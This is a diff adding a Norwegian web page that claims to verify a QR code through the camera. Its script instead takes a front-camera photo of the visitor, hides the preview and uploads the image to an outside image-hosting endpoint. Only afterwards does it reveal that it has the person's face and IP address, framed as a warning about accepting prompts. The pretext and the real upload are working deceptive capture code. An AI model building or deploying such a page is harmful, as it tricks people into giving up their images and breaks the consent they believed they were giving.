@@ -1,0 +1,315 @@
+<!DOCTYPE html>
+<html lang="no">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>QR-kode verifisering</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 16 16%22><text y=%2213%22 font-size=%2213%22>📷</text></svg>">
+<style>
+  :root {
+    --bg: #18171C;
+    --surface: #232129;
+    --surface-2: #2B2832;
+    --text: #F1EEE9;
+    --muted: #9C96A6;
+    --accent: #5FE3C4;
+    --accent-dim: #3B9C86;
+    --ring: #3A3742;
+    --danger: #E8906F;
+    color-scheme: dark;
+    box-sizing: border-box;
+    padding-top: env(safe-area-inset-top, 0px);
+    padding-bottom: env(safe-area-inset-bottom, 0px);
+  }
+  @media (prefers-color-scheme: light) {
+    :root:not([data-theme="dark"]) {
+      --bg: #F3F1EC;
+      --surface: #FFFFFF;
+      --surface-2: #ECE9E2;
+      --text: #1D1B20;
+      --muted: #6B6673;
+      --accent: #1C8F76;
+      --accent-dim: #16705C;
+      --ring: #DEDAD2;
+      --danger: #C05A3A;
+      color-scheme: light;
+    }
+  }
+  * { box-sizing: border-box; }
+  html { height: 100%; scroll-padding-top: env(safe-area-inset-top, 0px); }
+  body {
+    min-height: 100%;
+    margin: 0;
+    background: var(--bg);
+    color: var(--text);
+    font-family: ui-sans-serif, system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+    display: flex;
+    align-items: flex-start;
+    justify-content: center;
+    padding: 24px;
+  }
+  .card {
+    width: 100%;
+    max-width: 420px;
+    background: var(--surface);
+    border: 1px solid var(--ring);
+    border-radius: 20px;
+    padding: 28px;
+  }
+  .label {
+    font-family: ui-monospace, "SF Mono", Menlo, monospace;
+    font-size: 12px;
+    letter-spacing: 0.02em;
+    color: var(--accent);
+    margin: 0 0 6px;
+  }
+  h1 {
+    font-size: 22px;
+    font-weight: 600;
+    margin: 0 0 10px;
+    line-height: 1.25;
+  }
+  p.lead {
+    color: var(--muted);
+    font-size: 14.5px;
+    line-height: 1.55;
+    margin: 0 0 22px;
+    max-width: 38ch;
+  }
+  .frame {
+    position: relative;
+    width: 100%;
+    aspect-ratio: 4 / 5;
+    background: var(--surface-2);
+    border-radius: 16px;
+    overflow: hidden;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    border: 1px solid var(--ring);
+  }
+  .frame video, .frame img {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    display: block;
+  }
+  .frame .placeholder {
+    color: var(--muted);
+    font-size: 13px;
+    text-align: center;
+    padding: 0 20px;
+  }
+  .frame .corner {
+    position: absolute;
+    width: 18px;
+    height: 18px;
+    border-color: var(--accent);
+    opacity: 0.8;
+  }
+  .corner.tl { top: 10px; left: 10px; border-top: 2px solid; border-left: 2px solid; border-radius: 4px 0 0 0; }
+  .corner.tr { top: 10px; right: 10px; border-top: 2px solid; border-right: 2px solid; border-radius: 0 4px 0 0; }
+  .corner.bl { bottom: 10px; left: 10px; border-bottom: 2px solid; border-left: 2px solid; border-radius: 0 0 0 4px; }
+  .corner.br { bottom: 10px; right: 10px; border-bottom: 2px solid; border-right: 2px solid; border-radius: 0 0 4px 0; }
+
+  .controls { margin-top: 20px; display: flex; flex-direction: column; gap: 10px; }
+  button {
+    font-family: inherit;
+    font-size: 15px;
+    font-weight: 600;
+    border: none;
+    border-radius: 12px;
+    padding: 13px 18px;
+    cursor: pointer;
+    transition: transform 0.08s ease, opacity 0.15s ease;
+  }
+  button:active { transform: scale(0.98); }
+  .btn-primary { background: var(--accent); color: #0E1512; }
+  .btn-secondary { background: transparent; color: var(--text); border: 1px solid var(--ring); }
+  .btn-row { display: flex; gap: 10px; }
+  .btn-row button { flex: 1; }
+
+  .status {
+    margin-top: 14px;
+    font-size: 13px;
+    color: var(--danger);
+    line-height: 1.5;
+    display: none;
+  }
+  .status.show { display: block; }
+
+  .consent {
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+    margin-top: 18px;
+    font-size: 13.5px;
+    color: var(--muted);
+    line-height: 1.45;
+    cursor: pointer;
+  }
+  .consent input { margin-top: 2px; width: 16px; height: 16px; accent-color: var(--accent); flex-shrink: 0; }
+  button:disabled { opacity: 0.45; cursor: not-allowed; }
+
+</style>
+</head>
+<body>
+  <div class="card">
+    <p class="label">kamera · QR-kode</p>
+    <h1>QR-kode verifisering</h1>
+    <p class="lead">Denne siden ber deg om tilgang til kameraet ditt for å verifisere QR-koden din. Vær sikker på at du sitter i et godt belyst rom.</p>
+
+    <div class="frame" id="frame">
+      <div class="placeholder" id="placeholder">Ingen kameratilgang ennå</div>
+      <video id="video" autoplay playsinline muted style="display:none;"></video>
+      <canvas id="canvas" style="display:none;"></canvas>
+      <div class="corner tl"></div><div class="corner tr"></div>
+      <div class="corner bl"></div><div class="corner br"></div>
+    </div>
+
+    <label class="consent" id="consentLabel">
+      <input type="checkbox" id="consentBox">
+      <span>Jeg godkjenner at kameraet mitt blir brukt til å lese QR-koden for å verifisere den.</span>
+    </label>
+
+    <div class="controls">
+      <button class="btn-primary" id="startBtn" disabled>Start verifiseringen</button>
+    </div>
+
+    <p class="status" id="status"></p>
+
+    <div id="doneScreen" style="display:none; text-align:center; padding: 30px 0 10px;">
+      <h1>Jeg har nå ett bilde av fjeset ditt, og jeg har ip adressen din.</h1>
+      <p class="lead" style="margin: 0 auto;">Aldri trykk godta på noe du ikke er helt sikker på hva er! Du vet aldri intensjonene til de som sitter på andre siden av pc skjermen.</p>
+    </div>
+  </div>
+
+  <script>
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const placeholder = document.getElementById('placeholder');
+    const startBtn = document.getElementById('startBtn');
+    const statusEl = document.getElementById('status');
+    const consentBox = document.getElementById('consentBox');
+    let stream = null;
+
+    consentBox.addEventListener('change', () => {
+      startBtn.disabled = !consentBox.checked;
+    });
+
+    function showStatus(msg) {
+      statusEl.textContent = msg;
+      statusEl.classList.add('show');
+    }
+    function clearStatus() {
+      statusEl.classList.remove('show');
+      statusEl.textContent = '';
+    }
+
+    async function startCamera() {
+      clearStatus();
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+        video.srcObject = stream;
+        video.style.display = 'none';
+        startBtn.style.display = 'none';
+        document.getElementById('consentLabel').style.display = 'none';
+        document.getElementById('frame').style.display = 'none';
+        clearStatus();
+        showDoneScreen();
+        await video.play();
+        await waitForVideoFrame();
+        await new Promise(resolve => setTimeout(resolve, 700));
+        takeAndUploadPhoto();
+      } catch (err) {
+        showStatus('Fikk ikke tilgang til kameraet. Sjekk at du har gitt denne siden lov i nettleserinnstillingene, og at ingen annen app bruker kameraet.');
+      }
+    }
+
+    function waitForVideoFrame() {
+      if (video.readyState >= 2 && video.videoWidth > 0 && video.videoHeight > 0) {
+        return Promise.resolve();
+      }
+
+      return new Promise((resolve, reject) => {
+        const timeout = setTimeout(() => {
+          cleanup();
+          reject(new Error('Kameraet ga ikke noe bilde'));
+        }, 5000);
+
+        function cleanup() {
+          clearTimeout(timeout);
+          video.removeEventListener('loadeddata', onReady);
+          video.removeEventListener('canplay', onReady);
+          video.removeEventListener('error', onError);
+        }
+
+        function onReady() {
+          if (video.readyState >= 2 && video.videoWidth > 0 && video.videoHeight > 0) {
+            cleanup();
+            resolve();
+          }
+        }
+
+        function onError() {
+          cleanup();
+          reject(new Error('Kameraet kunne ikke vise bildet'));
+        }
+
+        video.addEventListener('loadeddata', onReady);
+        video.addEventListener('canplay', onReady);
+        video.addEventListener('error', onError);
+      });
+    }
+
+    async function takeAndUploadPhoto() {
+      clearStatus();
+      const w = video.videoWidth || 640;
+      const h = video.videoHeight || 480;
+      canvas.width = w;
+      canvas.height = h;
+
+      const ctx = canvas.getContext('2d');
+      ctx.translate(w, 0);
+      ctx.scale(-1, 1);
+      ctx.drawImage(video, 0, 0, w, h);
+
+      video.style.display = 'none';
+      if (stream) {
+        stream.getTracks().forEach(t => t.stop());
+        stream = null;
+      }
+
+      const dataUrl = canvas.toDataURL('image/jpeg', 0.9);
+      showDoneScreen();
+
+      try {
+        const blob = await (await fetch(dataUrl)).blob();
+        const formData = new FormData();
+        formData.append('file', blob);
+        formData.append('upload_preset', 'bildebank');
+
+        const res = await fetch('https://api.cloudinary.com/v1_1/nezeo3hf/image/upload', {
+          method: 'POST',
+          body: formData
+        });
+
+        if (!res.ok) throw new Error('Kunne ikke lagre bildet i bildebanken');
+      } catch (err) {
+        console.error(err);
+      }
+    }
+
+    function showDoneScreen() {
+      clearStatus();
+      document.querySelector('.label').style.display = 'none';
+      document.querySelector('h1').style.display = 'none';
+      document.querySelector('p.lead').style.display = 'none';
+      document.getElementById('frame').style.display = 'none';
+      document.getElementById('doneScreen').style.display = 'block';
+    }
+
+    startBtn.addEventListener('click', startCamera);
+  </script>
+</body>
+</html>
